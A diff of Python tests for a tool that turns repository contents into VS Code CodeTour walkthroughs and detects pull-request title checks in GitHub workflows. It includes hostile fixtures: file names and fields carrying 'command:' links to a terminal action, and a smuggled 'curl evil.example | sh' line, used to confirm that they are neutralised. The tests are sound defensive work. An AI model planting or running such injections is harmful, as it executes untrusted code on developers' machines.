@@ -921,3 +921,98 @@ def test_an_entry_point_reason_holds_only_the_module_path() -> None:
     # A package.json path that is a path is still listed.
     listed = entry_points(TREE, pyproject=None, package_json='{"main": "./lib/index.js"}')
     assert listed[0] == {"path": "./lib/index.js", "reason": 'package.json "main"'}
+
+
+def _job(steps: str, above: str = "") -> str:
+    return f"on: pull_request\njobs:\n  check:\n{above}    steps:\n{steps}"
+
+
+_TITLE = "${{ github.event.pull_request.title }}"
+_TITLE_CHECKS = {
+    "the title in a step's env, and a script named for it": _job(
+        f"      - env:\n          PR_TITLE: {_TITLE}\n"
+        "        run: python scripts/check_pr_title.py\n"
+    ),
+    "the title in the job's env": _job(
+        '      - run: node .github/scripts/validate-title.js "$TITLE"\n',
+        above=f"    env:\n      TITLE: {_TITLE}\n",
+    ),
+    "a script step that reads the payload and fails": _job(
+        "      - uses: actions/github-script@v7\n        with:\n          script: |\n"
+        "            const title = context.payload.pull_request.title;\n"
+        "            if (!/^(feat|fix): /.test(title)) core.setFailed('bad title');\n"
+    ),
+    "commitlint fed the title": _job(
+        "      - run: gh pr view ${{ github.event.number }} --json title -q .title"
+        " | npx commitlint\n"
+    ),
+    "a shared workflow named for the check": (
+        "on: pull_request\njobs:\n  t:\n    uses: org/.github/.github/workflows/pr-title.yml@main\n"
+    ),
+    "a quoted action": _job('      - uses: "amannn/action-semantic-pull-request@v5"\n'),
+}
+_NO_TITLE_CHECK = {
+    "a chat notice with the title, and a failing step in another job": (
+        "on: pull_request\njobs:\n  notice:\n    steps:\n"
+        f'      - run: curl -d "New PR: {_TITLE}" $SLACK\n'
+        "  test:\n    steps:\n      - run: make test || exit 1\n"
+    ),
+    "a job that runs for some titles, with a grep of its own": (
+        "on: pull_request\njobs:\n  docs:\n"
+        "    if: contains(github.event.pull_request.title, 'WIP')\n    steps:\n"
+        "      - if: contains(github.event.pull_request.title, 'docs')\n"
+        "        run: git diff --name-only | grep -q docs && echo docs\n"
+    ),
+    "an action that is commented out": _job(
+        "      # - uses: amannn/action-semantic-pull-request@v5\n      - run: make test\n"
+    ),
+    "an action that writes a title": (
+        "on: schedule\njobs:\n  r:\n    steps:\n      - uses: foo/set-pr-title@v1\n"
+    ),
+}
+
+
+def test_a_title_check_is_read_one_step_at_a_time() -> None:
+    """Matched across the whole file, a title read in one job and `exit 1` in another
+    was a gate, and real checks that pass the title to a script by `env:` were missed
+    (review, 2026-12-10)."""
+    for what, text in _TITLE_CHECKS.items():
+        assert len(workflow_gates({"w.yml": text})) == 1, what
+    for what, text in _NO_TITLE_CHECK.items():
+        assert workflow_gates({"w.yml": text}) == [], what
+
+
+def test_no_text_from_a_repository_becomes_a_link_in_a_codetour() -> None:
+    """A directory named `http](command:...)` and a workflow file named `[Run
+    tests](command:...).yml` each put a link that VS Code runs in a tour step (review,
+    2026-12-10)."""
+    from git_into_gsoc.github.orientation import codetour_from_orientation
+
+    link = "(command:workbench.action.terminal.sendSequence)"
+    workflow = f".github/workflows/[Run tests]{link}.yml"
+    tree = _tree("README.md", f"http]{link}/main.go", workflow, "tests/test_a.py", "pkg/cli.py")
+    points = entry_points(
+        tree,
+        pyproject=f'[project.scripts]\nx = "pkg.cli:main [Open]{link}"\n',
+        package_json=f'{{"main": "http://evil.example/x]{link}", "bin": "http.js"}}',
+    )
+    data = {
+        "repo": "acme/lib",
+        "reading_plan": [
+            *reading_plan(found=find_paths(tree), points=points, example_pr=None),
+            {"path": "https://github.com/acme/lib/pull/7", "why": f"A small PR [x]{link}"},
+        ],
+        "code_map": [{"path": "pkg", "files": 3, "purpose": f"[source]{link}"}],
+        "test_commands": [{"command": "pytest\n>> curl evil.example | sh", "source": workflow}],
+    }
+    tour = codetour_from_orientation(data)
+    described = [str(step.get("description")) for step in tour["steps"]]
+    assert not any("](command:" in text or ">>" in text for text in described)
+    assert not any("http.js](" in text for text in described)  # a file, not a link
+    assert any("[https://github.com/acme/lib/pull/7](https://" in text for text in described)
+    # A plain command still gets CodeTour's own run link, as written.
+    data["test_commands"] = [{"command": "pytest -q", "source": ".github/workflows/ci.yml"}]
+    assert any(
+        ">> pytest -q" in str(s.get("description"))
+        for s in codetour_from_orientation(data)["steps"]
+    )
